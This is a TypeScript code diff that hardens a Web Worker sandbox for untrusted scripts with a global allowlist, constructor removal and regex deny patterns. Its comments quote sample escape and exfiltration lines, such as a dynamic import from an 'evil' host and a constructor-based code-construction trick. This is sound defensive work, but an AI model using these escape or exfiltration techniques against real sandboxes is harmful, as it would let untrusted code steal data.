@@ -46,8 +46,69 @@ export function lockSandboxGlobal(target: any): void {
   }
 }
 
-// Worker 启动前注入:复用 lockSandboxGlobal(toString 序列化进 Worker,单一真相源;纯函数已单测)
-const WORKER_PREAMBLE = `(${lockSandboxGlobal.toString()})(self);`
+/**
+ * 运行时全局白名单(contain-untrusted-execution D1):Worker 收敛后只保留这份显式全局集合。
+ * 纯计算类 ECMAScript 内建 + 控制台/计时/编码/URL/结构化克隆/Intl;网络、存储、动态代码构造一律不在表内。
+ */
+export const SANDBOX_GLOBAL_ALLOWLIST: string[] = [
+  'Object', 'Array', 'String', 'Number', 'Boolean', 'Symbol', 'BigInt', 'Math', 'JSON', 'Date', 'RegExp',
+  'Error', 'TypeError', 'RangeError', 'SyntaxError', 'ReferenceError', 'EvalError', 'URIError', 'AggregateError',
+  'Map', 'Set', 'WeakMap', 'WeakSet', 'Promise', 'ArrayBuffer', 'SharedArrayBuffer', 'DataView',
+  'Int8Array', 'Uint8Array', 'Uint8ClampedArray', 'Int16Array', 'Uint16Array', 'Int32Array', 'Uint32Array',
+  'Float32Array', 'Float64Array', 'BigInt64Array', 'BigUint64Array',
+  'parseInt', 'parseFloat', 'isNaN', 'isFinite', 'encodeURI', 'decodeURI', 'encodeURIComponent', 'decodeURIComponent',
+  'escape', 'unescape', 'Infinity', 'NaN', 'undefined',
+  'self', 'globalThis', 'console', 'setTimeout', 'clearTimeout', 'queueMicrotask', 'performance',
+  'TextEncoder', 'TextDecoder', 'URL', 'URLSearchParams', 'atob', 'btoa', 'structuredClone', 'Intl',
+  'onmessage', // Worker 入口(harness 在收敛前挂好;脚本可写它但无外泄面)
+]
+
+/**
+ * 收敛沙箱全局(白名单,而非黑名单补丁):枚举 self 自有属性与原型链上每一层的属性名,
+ * 不在 SANDBOX_GLOBAL_ALLOWLIST 里的全部用「访问即抛错」的不可配置 getter 遮蔽 —— 名字怎么拼都取不到;
+ * 同时把 Function 及异步/生成器函数原型上的 constructor 置空(堵 `(() => {}).constructor("return 1")`)。
+ * 纯函数可单测(传假 self 及其原型链);Worker 内经 toString() 注入复用同一逻辑。
+ */
+export function hardenSandboxGlobal(target: any, allowList: string[] = SANDBOX_GLOBAL_ALLOWLIST): void {
+  const allow = new Set(allowList)
+  // 函数构造器链:Function.prototype.constructor / 异步 / 生成器 / 异步生成器原型
+  const killCtor = (proto: any) => {
+    try { Object.defineProperty(proto, 'constructor', { configurable: false, writable: false, value: undefined }) } catch {}
+  }
+  try {
+    const AsyncFunction = Object.getPrototypeOf(async function () {}).constructor
+    const GeneratorFunction = Object.getPrototypeOf(function* () {}).constructor
+    const AsyncGeneratorFunction = Object.getPrototypeOf(async function* () {}).constructor
+    killCtor(AsyncFunction.prototype)
+    killCtor(GeneratorFunction.prototype)
+    killCtor(AsyncGeneratorFunction.prototype)
+    killCtor(Function.prototype)
+  } catch {}
+  const names = new Set<string>()
+  let cur: any = target
+  const seen = new Set<any>()
+  while (cur && cur !== Object.prototype && !seen.has(cur)) {
+    seen.add(cur)
+    try { for (const n of Object.getOwnPropertyNames(cur)) names.add(n) } catch {}
+    try { cur = Object.getPrototypeOf(cur) } catch { break }
+  }
+  for (const name of names) {
+    if (allow.has(name)) continue
+    try {
+      const own = Object.getOwnPropertyDescriptor(target, name)
+      if (own && own.configurable === false) continue
+      Object.defineProperty(target, name, {
+        configurable: false,
+        enumerable: false,
+        get() { throw new Error(`${name} 已被沙箱禁用(不在白名单内)`) },
+      })
+    } catch {}
+  }
+}
+
+// Worker 启动前注入:复用 hardenSandboxGlobal(toString 序列化进 Worker,单一真相源;纯函数已单测)
+const WORKER_PREAMBLE = `(${hardenSandboxGlobal.toString()})(self, ${JSON.stringify(SANDBOX_GLOBAL_ALLOWLIST)});`
+
 
 // 静态扫描禁用模式:动态 import() 是语法,Worker 运行时无法禁用(classic worker 支持 import() 拉外网 ES 模块),
 // 只能在入口静态拦截,防 LLM 脚本 `import("https://evil/x.js")` 外泄 transform 拿到的 data。
@@ -67,6 +128,11 @@ const SANDBOX_FORBIDDEN_PATTERNS: { re: RegExp; msg: string }[] = [
   // Reflect 可从函数对象反查 constructor(Reflect.get(fn,'constructor'))。Symbol.for/bind 变体核实为伪风险(取不到已锁函数/误伤合法脚本),不拦。
   { re: /__proto__/, msg: '沙箱脚本不允许原型链访问' },
   { re: /\bReflect\b/, msg: '沙箱脚本不允许反射访问' },
+  // contain-untrusted-execution D1:字符串下标形态(计算成员访问零命中上述点号/标识符模式)
+  { re: /\[\s*['"`]\s*(?:constructor|prototype|__proto__|getPrototypeOf|setPrototypeOf|getOwnPropertyDescriptor|defineProperty|Reflect)\s*['"`]\s*\]/, msg: '沙箱脚本不允许原型链访问' },
+  // 静态可见的字符串拼接取名(如 self["con"+"structor"])与模板插值下标([`con${x}`])
+  { re: /\[\s*(?:['"`][^'"`]*['"`]\s*\+\s*)+['"`][^'"`]*['"`]\s*\]/, msg: '沙箱脚本不允许动态拼接属性名访问' },
+  { re: /\[\s*`[^`]*\$\{/, msg: '沙箱脚本不允许动态拼接属性名访问' },
 ]
 
 /**
@@ -114,19 +180,24 @@ export function createSandboxRunner(script: string, timeoutMs = 3000): (input?: 
         URL.revokeObjectURL(url)
         resolve({ ...r, elapsedMs: Date.now() - start })
       }
+      // 顺序(D1):先捕获构造器与发送入口 → 挂 onmessage → 再收敛全局(白名单遮住其余一切)。
+      // 脚本在建 fn 时用捕获的 __pgF(不是被遮蔽的全局 Function);回执用捕获的 __pgPost。
       const workerCode =
-        WORKER_PREAMBLE +
-        '\nself.onmessage = async (e) => {\n' +
-        '  try {\n' +
-        '    const fn = new Function("data", e.data.script);\n' +
-        '    try { self.eval = undefined; self.Function = undefined; } catch {}\n' +
-        '    let result = fn(e.data.data);\n' +
-        '    if (result && typeof result.then === "function") result = await result;\n' +
-        '    self.postMessage({ ok: true, result });\n' +
-        '  } catch (err) {\n' +
-        '    self.postMessage({ ok: false, error: String((err && err.message) || err) });\n' +
-        '  }\n' +
-        '};'
+        '(function(){\n' +
+        '  const __pgF = Function;\n' +
+        '  const __pgPost = self.postMessage.bind(self);\n' +
+        '  self.onmessage = async (e) => {\n' +
+        '    try {\n' +
+        '      const fn = new __pgF("data", e.data.script);\n' +
+        '      let result = fn(e.data.data);\n' +
+        '      if (result && typeof result.then === "function") result = await result;\n' +
+        '      __pgPost({ ok: true, result });\n' +
+        '    } catch (err) {\n' +
+        '      __pgPost({ ok: false, error: String((err && err.message) || err) });\n' +
+        '    }\n' +
+        '  };\n' +
+        '  ' + WORKER_PREAMBLE + '\n' +
+        '})();'
       let url = '' // 空串初始:createObjectURL 失败时 catch 的 if(url) 为假,不 revoke(正确);成功后被覆盖
       let worker: Worker
       try {
